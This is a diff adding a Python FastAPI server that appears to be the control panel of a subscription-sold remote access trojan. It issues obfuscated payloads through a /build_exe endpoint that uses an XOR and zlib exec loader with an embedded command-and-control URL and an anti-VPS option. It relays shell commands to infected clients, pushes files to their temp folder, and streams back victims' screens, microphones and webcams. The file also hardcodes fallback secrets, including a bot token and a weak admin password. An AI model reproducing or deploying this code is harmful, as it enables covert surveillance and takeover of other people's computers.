@@ -1,0 +1,420 @@
+# language: Python, file: server.py, runtime: Python 3.11+
+import json, base64, secrets, time, asyncio, contextlib, bcrypt, os, zlib, requests, subprocess, tempfile, shutil
+from datetime import datetime, timedelta, timezone
+from contextlib import asynccontextmanager
+from fastapi import FastAPI, WebSocket, WebSocketDisconnect, Request, Response, Form, UploadFile, File
+from fastapi.responses import HTMLResponse, JSONResponse, FileResponse
+import uvicorn
+import firebase_admin
+from firebase_admin import credentials, firestore
+from google.cloud.firestore_v1.base_query import FieldFilter
+from starlette.websockets import WebSocketState
+from pydantic import BaseModel
+
+clients = {}
+admin_connections = {}
+active_users = set()
+
+# Безопасные настройки: Render возьмет их из Environment Variables
+TG_TOKEN = os.environ.get("TG_TOKEN", "9211105648:AAHsapmE7rjvx14YT7xv7BzmW9x13iOUiqQ")
+TG_ADMINS = os.environ.get("TG_ADMINS", "8107760465,8631414679").split(",")
+ADMIN_LOGIN = os.environ.get("ADMIN_LOGIN", "Nikt0sarik")
+ADMIN_PASSWORD = os.environ.get("ADMIN_PASSWORD", "123")
+CONTACT = "@WebKaraTeam"
+PORT = int(os.environ.get("PORT", "10000"))
+
+# Ищем ключ в защищенной папке Render
+try:
+    cred_path = "/etc/secrets/firebase-key.json"
+    if os.path.exists(cred_path):
+        cred = credentials.Certificate(cred_path)
+        firebase_admin.initialize_app(cred)
+        db = firestore.client()
+    else:
+        # Для локального теста
+        local_path = os.path.join(os.path.dirname(os.path.abspath(__file__)), "firebase-key.json")
+        if os.path.exists(local_path):
+            cred = credentials.Certificate(local_path)
+            firebase_admin.initialize_app(cred)
+            db = firestore.client()
+        else:
+            raise Exception("Firebase key not found")
+except Exception as e: 
+    print(f"CRITICAL ERROR: Firebase init failed - {e}")
+    raise SystemExit(1)
+
+def _w(coll, field, op, value): return coll.where(filter=FieldFilter(field, op, value))
+def _now() -> datetime: return datetime.now(timezone.utc)
+def _parse_iso(s):
+    if not s: return None
+    try:
+        dt = datetime.fromisoformat(str(s).replace("Z", "+00:00"))
+        if dt.tzinfo is None: dt = dt.replace(tzinfo=timezone.utc)
+        return dt
+    except: return None
+
+class LoginData(BaseModel): username: str; password: str
+class RegisterData(BaseModel): username: str; password: str
+class ActivateData(BaseModel): key: str; password: str
+class AdminActionData(BaseModel): username: str; action: str; amount: int = 0
+
+async def _to_thread(fn, *args, **kwargs): return await asyncio.to_thread(fn, *args, **kwargs)
+def _hash_password(plain: str) -> str: return bcrypt.hashpw(plain.encode(), bcrypt.gensalt()).decode()
+def _check_password(plain: str, stored: str) -> bool:
+    if stored.startswith("$2"):
+        try: return bcrypt.checkpw(plain.encode(), stored.encode())
+        except: return False
+    return secrets.compare_digest(plain, stored)
+
+def _create_session_sync(username: str, role: str) -> str:
+    token = secrets.token_urlsafe(32)
+    db.collection("sessions").document(token).set({"username": username, "role": role, "expires_at": (_now() + timedelta(days=7)).isoformat()})
+    return token
+
+async def create_session(username: str, role: str) -> str: return await _to_thread(_create_session_sync, username, role)
+
+def _validate_session_sync(token: str):
+    if not token: return None
+    doc = db.collection("sessions").document(token).get()
+    if not doc.exists: return None
+    d = doc.to_dict()
+    if _now() > _parse_iso(d.get("expires_at")): return None
+    return d
+
+async def validate_session(token: str): return await _to_thread(_validate_session_sync, token)
+
+def read_html_file(filename):
+    try:
+        with open(os.path.join(os.path.dirname(os.path.abspath(__file__)), filename), "r", encoding="utf-8") as f: return f.read()
+    except: return "<h1>Error: file not found</h1>"
+
+HTML_LOGIN = """<!DOCTYPE html><html><head><meta charset="UTF-8"><title>KARA | Login</title><style>body{background:#050505;color:#fff;font-family:'JetBrains Mono',monospace;display:flex;justify-content:center;align-items:center;height:100vh;margin:0;}.box{background:#0a0a0a;padding:40px;border-radius:8px;border:1px solid #4a0e4a;width:320px;text-align:center;}input{width:90%;padding:12px;margin:10px 0;background:#000;border:1px solid #4a0e4a;color:#fff;border-radius:4px;font-family:inherit;}button{width:100%;padding:12px;background:#ff00ff;color:#000;border:none;border-radius:4px;cursor:pointer;font-weight:bold;font-family:inherit;margin-top:10px;}button:hover{background:#d000d0;}.error{color:#ff3333;font-size:0.9em;margin-top:10px;}a{color:#ff00ff;text-decoration:none;font-size:0.8em;display:block;margin-top:15px;}</style></head><body><div class="box"><h2 style="color:#ff00ff;margin-bottom:20px;">KARA LOGIN</h2><form id="loginForm"><input type="text" id="username" placeholder="Login" required autocomplete="off"><input type="password" id="password" placeholder="Password" required><button type="submit">ENTER SYSTEM</button></form><div id="err" class="error"></div><a href="/register">Register</a></div><script>document.getElementById('loginForm').onsubmit=async(e)=>{e.preventDefault();const u=document.getElementById('username').value,p=document.getElementById('password').value;const r=await fetch('/login',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({username:u,password:p})});const d=await r.json();if(d.ok)window.location.href='/';else document.getElementById('err').innerText=d.error||'Error';};</script></body></html>"""
+HTML_REGISTER = """<!DOCTYPE html><html><head><meta charset="UTF-8"><title>KARA | Register</title><style>body{background:#050505;color:#fff;font-family:'JetBrains Mono',monospace;display:flex;justify-content:center;align-items:center;height:100vh;margin:0;}.box{background:#0a0a0a;padding:40px;border-radius:8px;border:1px solid #4a0e4a;width:320px;text-align:center;}input{width:90%;padding:12px;margin:10px 0;background:#000;border:1px solid #4a0e4a;color:#fff;border-radius:4px;font-family:inherit;}button{width:100%;padding:12px;background:#ff00ff;color:#000;border:none;border-radius:4px;cursor:pointer;font-weight:bold;font-family:inherit;margin-top:10px;}button:hover{background:#d000d0;}.error{color:#ff3333;font-size:0.9em;margin-top:10px;}a{color:#ff00ff;text-decoration:none;font-size:0.8em;display:block;margin-top:15px;}</style></head><body><div class="box"><h2 style="color:#ff00ff;margin-bottom:20px;">KARA REGISTER</h2><form id="regForm"><input type="text" id="username" placeholder="Login" required autocomplete="off"><input type="password" id="password" placeholder="Password" required><button type="submit">CREATE ACCOUNT</button></form><div id="err" class="error"></div><a href="/login">Login</a></div><script>document.getElementById('regForm').onsubmit=async(e)=>{e.preventDefault();const u=document.getElementById('username').value,p=document.getElementById('password').value;const r=await fetch('/register',{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify({username:u,password:p})});const d=await r.json();if(d.ok)window.location.href='/';else document.getElementById('err').innerText=d.error||'Error';};</script></body></html>"""
+
+@asynccontextmanager
+async def lifespan(app: FastAPI):
+    asyncio.create_task(_notify_worker())
+    yield
+
+app = FastAPI(lifespan=lifespan)
+
+def _cookie_kwargs(request: Request):
+    secure = request.url.scheme == "https" or request.headers.get("x-forwarded-proto") == "https"
+    return dict(max_age=604800, httponly=True, samesite="lax", secure=secure)
+
+@app.get("/")
+async def get_root(request: Request):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session: return HTMLResponse(HTML_LOGIN)
+    return HTMLResponse(read_html_file("index.html"))
+
+@app.get("/login")
+async def get_login(): return HTMLResponse(HTML_LOGIN)
+@app.get("/register")
+async def get_register(): return HTMLResponse(HTML_REGISTER)
+
+@app.post("/register")
+async def register(data: RegisterData):
+    if list(_w(db.collection("users"), "username", "==", data.username).limit(1).stream()): return JSONResponse({"error": "Username taken"}, status_code=400)
+    db.collection("users").add({"username": data.username, "password": _hash_password(data.password), "role": "user", "expires_at": None, "banned": False})
+    return {"ok": True}
+
+@app.post("/activate")
+async def activate(request: Request, data: ActivateData):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session: return JSONResponse({"error": "Not logged in"}, status_code=401)
+    docs = list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream())
+    if not docs: return JSONResponse({"error": "User not found"}, status_code=404)
+    u = docs[0]
+    if not _check_password(data.password, u.to_dict().get("password", "")): return JSONResponse({"error": "Wrong password"}, status_code=401)
+    keys = list(_w(db.collection("keys"), "key", "==", data.key).limit(1).stream())
+    if not keys: return JSONResponse({"error": "Invalid key"}, status_code=400)
+    k_doc = keys[0]; k_d = k_doc.to_dict()
+    if k_d.get("used_by") is not None: return JSONResponse({"error": "Key already used"}, status_code=400)
+    exp = (_now() + timedelta(days=k_d.get("days", 30))).isoformat()
+    def _do():
+        u.reference.update({"expires_at": exp}); k_doc.reference.update({"used_by": session["username"]})
+    await _to_thread(_do)
+    return {"ok": True}
+
+@app.post("/login")
+async def login(request: Request, data: LoginData):
+    docs = await _to_thread(lambda: list(_w(db.collection("users"), "username", "==", data.username).limit(1).stream()))
+    if not docs: return JSONResponse({"error": "Wrong login or password"}, status_code=401)
+    u = docs[0]; ud = u.to_dict()
+    if ud.get("banned"): return JSONResponse({"error": "You are banned"}, status_code=403)
+    if not _check_password(data.password, ud.get("password", "")): return JSONResponse({"error": "Wrong login or password"}, status_code=401)
+    token = await create_session(data.username, ud.get("role", "user"))
+    resp = JSONResponse({"ok": True}); resp.set_cookie(key="session_token", value=token, **_cookie_kwargs(request)); return resp
+
+@app.get("/logout")
+async def logout(request: Request):
+    token = request.cookies.get("session_token")
+    if token: await _to_thread(lambda: db.collection("sessions").document(token).delete())
+    resp = JSONResponse({"ok": True}); resp.delete_cookie("session_token", path="/"); return resp
+
+@app.get("/me")
+async def me(request: Request):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session: return {"role": "guest"}
+    def _do():
+        docs = list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream())
+        if docs:
+            u = docs[0].to_dict()
+            if u.get("banned"): return {"role": "guest"}
+            return {"role": u.get("role"), "username": session["username"], "expires_at": u.get("expires_at")}
+        return {"role": "guest"}
+    return await _to_thread(_do)
+
+@app.get("/get_users")
+async def get_users(request: Request):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session or session.get("role") != "admin": return JSONResponse({"error": "Access denied"}, status_code=403)
+    def _do():
+        users = []
+        for doc in db.collection("users").stream():
+            d = doc.to_dict()
+            users.append({"username": d.get("username"), "role": d.get("role", "user"), "expires_at": d.get("expires_at"), "banned": d.get("banned", False)})
+        return users
+    return {"users": await _to_thread(_do)}
+
+@app.post("/admin_action")
+async def admin_action(request: Request, data: AdminActionData):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session or session.get("role") != "admin": return JSONResponse({"error": "Access denied"}, status_code=403)
+    if data.username == ADMIN_LOGIN and data.action in ["ban", "remove_admin", "remove_days"]: return JSONResponse({"error": "Cannot modify main admin"}, status_code=400)
+
+    def _do():
+        docs = list(_w(db.collection("users"), "username", "==", data.username).limit(1).stream())
+        if not docs: return False
+        u = docs[0]; ud = u.to_dict()
+        if data.action == "ban": u.reference.update({"banned": True})
+        elif data.action == "unban": u.reference.update({"banned": False})
+        elif data.action == "make_admin": u.reference.update({"role": "admin"})
+        elif data.action == "remove_admin": u.reference.update({"role": "user"})
+        elif data.action == "add_days":
+            exp = _parse_iso(ud.get("expires_at")) or _now()
+            u.reference.update({"expires_at": (exp + timedelta(days=data.amount)).isoformat()})
+        elif data.action == "remove_days":
+            exp = _parse_iso(ud.get("expires_at"))
+            if exp: u.reference.update({"expires_at": (exp - timedelta(days=data.amount)).isoformat()})
+        return True
+    ok = await _to_thread(_do)
+    return {"ok": True} if ok else {"error": "User not found"}
+
+@app.post("/generate_key")
+async def gen_key(days: int, request: Request):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session or session["role"] != "admin": return {"error": "access denied"}
+    import random, string
+    key = f"KARA-{''.join(random.choices(string.ascii_uppercase + string.digits, k=6))}"
+    await _to_thread(lambda: db.collection("keys").add({"key": key, "days": days, "used_by": None}))
+    return {"key": key}
+
+@app.get("/get_keys")
+async def get_keys(request: Request):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session or session["role"] != "admin": return {"keys": []}
+    def _do(): return [{"key": d.to_dict().get("key"), "days": d.to_dict().get("days")} for d in db.collection("keys").stream() if d.to_dict().get("used_by") is None]
+    return {"keys": await _to_thread(_do)}
+
+@app.post("/upload_chunk")
+async def upload_chunk(request: Request, client_id: str = Form(...), file_id: str = Form(...), chunk_index: int = Form(...), total_chunks: int = Form(...), filename: str = Form(...), path: str = Form("%TEMP%"), chunk: UploadFile = File(...)):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session or client_id not in clients: return {"error": "client offline"}
+    chunk_data = await chunk.read()
+    header = {"file": {"file_id": file_id, "filename": filename, "chunk_index": chunk_index, "total_chunks": total_chunks, "path": path, "size": len(chunk_data)}}
+    try:
+        if clients[client_id]["ws"].client_state != WebSocketState.CONNECTED: return {"error": "client ws disconnected"}
+        await clients[client_id]["ws"].send_text(json.dumps(header))
+        await clients[client_id]["ws"].send_bytes(chunk_data)
+        return {"status": "ok"}
+    except Exception as e: return {"error": str(e)}
+
+@app.post("/build_exe")
+async def build_exe(request: Request, name: str = Form("client"), mutex: str = Form("KARAR_DEFAULT"), comment: str = Form(""), stub: str = Form("python"), antivps: bool = Form(False)):
+    session = await validate_session(request.cookies.get("session_token"))
+    if not session: return JSONResponse({"error": "Not auth"}, status_code=403)
+    
+    owner = session["username"]
+    safe_name = "".join(c for c in name if c.isalnum() or c in "._-") or "client"
+    
+    base_url = os.environ.get("PUBLIC_BASE", "").strip().rstrip("/")
+    if not base_url: return JSONResponse({"error": "PUBLIC_BASE not configured"}, status_code=500)
+    if base_url.startswith("https://"): base_url = "wss://" + base_url[len("https://"):]
+    elif base_url.startswith("http://"): base_url = "ws://" + base_url[len("http://"):]
+    if not base_url.endswith("/ws/client"): base_url = f"{base_url}/ws/client"
+
+    dir_path = os.path.dirname(os.path.abspath(__file__))
+    try:
+        with open(os.path.join(dir_path, "client2.py"), "r", encoding="utf-8") as f: payload_code = f.read()
+    except FileNotFoundError: return JSONResponse({"error": "client2.py not found"}, status_code=500)
+
+    token = secrets.token_urlsafe(24)
+    client_id = f"{safe_name}_{secrets.token_hex(3)}"
+    
+    config = {"owner": owner, "server": base_url, "token": token, "client_id": client_id, "mutex": mutex, "antivps": antivps}
+    key = "Nikt0Key"
+    encrypted = "".join(chr(ord(ch) ^ ord(key[i % len(key)])) for i, ch in enumerate(json.dumps(config)))
+    enc_b64 = base64.b64encode(encrypted.encode()).decode()
+    
+    final_payload = payload_code.replace('CFG_B64 = "CFG_B64"', f'CFG_B64 = "{enc_b64}"').replace('CFG_KEY = "CFG_KEY"', f'CFG_KEY = "{key}"')
+
+    def _reg():
+        db.collection("client_tokens").document(client_id).set({"token": token, "owner": owner, "name": client_id})
+    await _to_thread(_reg)
+
+    if stub == "python":
+        compressed = zlib.compress(final_payload.encode())
+        xor_key = secrets.token_bytes(16)
+        key_b64 = base64.b64encode(xor_key).decode()
+        xor_data = bytes([b ^ xor_key[i % len(xor_key)] for i, b in enumerate(compressed)])
+        enc_payload = base64.b64encode(xor_data).decode()
+        
+        loader = f"""import zlib, base64
+key = base64.b64decode("{key_b64}")
+data = base64.b64decode("{enc_payload}")
+raw = bytes([b ^ key[i % len(key)] for i, b in enumerate(data)])
+exec(zlib.decompress(raw).decode())
+"""
+        return Response(content=loader, media_type="text/plain", headers={"Content-Disposition": f"attachment; filename={safe_name}.py"})
+
+    return JSONResponse({"error": "Only Python is supported"}, status_code=400)
+
+_notify_lock = asyncio.Lock()
+_notify_pending = False
+
+async def _notify_worker():
+    global _notify_pending
+    while True:
+        await asyncio.sleep(0.15)
+        async with _notify_lock:
+            if not _notify_pending: continue
+            _notify_pending = False
+        await _do_notify()
+
+async def _do_notify():
+    if not admin_connections: return
+    snapshot = list(clients.items())
+    for ws, sess in list(admin_connections.items()):
+        try:
+            clist = []
+            for cid, c in snapshot:
+                if sess.get("role") == "admin" or c.get("owner") == sess.get("username"):
+                    clist.append({
+                        "id": cid,
+                        "name": c.get("name", cid),
+                        "owner": c.get("owner", "Unknown"),
+                        "status": "online"
+                    })
+            await ws.send_text(json.dumps({"type": "clients", "clients": clist}))
+        except Exception as e:
+            pass
+
+async def notify_clients():
+    global _notify_pending
+    async with _notify_lock: _notify_pending = True
+
+async def _broadcast_admin(payload: str, owner: str):
+    for ws, sess in list(admin_connections.items()):
+        if sess.get("role") == "admin" or sess.get("username") == owner:
+            try: await ws.send_text(payload)
+            except: pass
+
+@app.websocket("/ws/admin")
+async def websocket_admin(websocket: WebSocket):
+    await websocket.accept()
+    session = await validate_session(websocket.cookies.get("session_token"))
+    if not session: await websocket.close(code=4401); return
+    
+    def _check_ban():
+        docs = list(_w(db.collection("users"), "username", "==", session["username"]).limit(1).stream())
+        if docs and docs[0].to_dict().get("banned"): return True
+        return False
+    if await _to_thread(_check_ban): await websocket.close(code=4403); return
+
+    username = session["username"]; active_users.add(username)
+    admin_connections[websocket] = session
+    try:
+        await notify_clients()
+        while True:
+            data = await websocket.receive()
+            if data.get("type") == "websocket.disconnect": break
+            if not data.get("text"): continue
+            try: msg = json.loads(data["text"])
+            except: continue
+            if msg.get("action") == "command":
+                cid, cmd = msg.get("client_id"), msg.get("cmd")
+                target = clients.get(cid)
+                if target and (session.get("role") == "admin" or target.get("owner") == username):
+                    try: await target["ws"].send_text(json.dumps({"cmd": cmd}))
+                    except: pass
+            elif msg.get("action") == "message":
+                cid, text = msg.get("client_id"), msg.get("text")
+                target = clients.get(cid)
+                if target and (session.get("role") == "admin" or target.get("owner") == username):
+                    try: await target["ws"].send_text(json.dumps({"type": "message", "text": text}))
+                    except: pass
+    except: pass
+    finally:
+        active_users.discard(username); admin_connections.pop(websocket, None)
+
+@app.websocket("/ws/client/{client_id}")
+async def websocket_client(websocket: WebSocket, client_id: str, token: str = ""):
+    await websocket.accept()
+    key = client_id.lower()
+    def _get_token_from_db():
+        doc = db.collection("client_tokens").document(key).get()
+        return doc.to_dict() if doc.exists else None
+    info = await _to_thread(_get_token_from_db)
+    
+    if not info or not secrets.compare_digest(token, info.get("token", "")): await websocket.close(code=4403); return
+    
+    clients[key] = {"ws": websocket, "owner": info.get("owner", "Unknown"), "last_seen": time.time(), "name": info.get("name", key)}
+    await notify_clients()
+    
+    try:
+        while True:
+            data = await websocket.receive()
+            if data.get("type") == "websocket.disconnect": break
+            if "bytes" in data and data["bytes"]:
+                bin_data = data["bytes"]
+                if bin_data.startswith(b"SCREEN:"):
+                    for ws_admin, sess in list(admin_connections.items()):
+                        if sess.get("role") == "admin" or sess.get("username") == info.get("owner"):
+                            try:
+                                await ws_admin.send_text(json.dumps({"type": "screen_frame_bin", "client_id": key}))
+                                await ws_admin.send_bytes(bin_data[7:])
+                            except: pass
+                elif bin_data.startswith(b"MIC:"):
+                    for ws_admin, sess in list(admin_connections.items()):
+                        if sess.get("role") == "admin" or sess.get("username") == info.get("owner"):
+                            try:
+                                await ws_admin.send_text(json.dumps({"type": "mic_frame", "client_id": key}))
+                                await ws_admin.send_bytes(bin_data[4:])
+                            except: pass
+                continue
+            if not data.get("text"): continue
+            try: msg = json.loads(data["text"])
+            except: continue
+            mtype = msg.get("type")
+            if mtype == "ping":
+                await websocket.send_text(json.dumps({"type": "pong"}))
+            elif mtype in ["log", "message", "webcam_frame"]:
+                await _broadcast_admin(json.dumps({"type": mtype, "client_id": key, "text": msg.get("text", ""), "data": msg.get("data", "")}), info.get("owner"))
+    except: pass
+    finally:
+        cur = clients.get(key)
+        if cur and cur["ws"] is websocket: clients.pop(key, None)
+        await notify_clients()
+
+@app.get("/{filename}")
+async def serve_static(filename: str):
+    if ".." in filename or "/" in filename or "\\" in filename: return Response(status_code=404)
+    file_path = os.path.join(os.path.dirname(os.path.abspath(__file__)), filename)
+    if os.path.isfile(file_path): return FileResponse(file_path)
+    return Response(status_code=404)
+
+if __name__ == "__main__":
+    if os.name == "nt": os.system("")
+    uvicorn.run(app, host="0.0.0.0", port=PORT, ws_max_size=200 * 1024 * 1024)
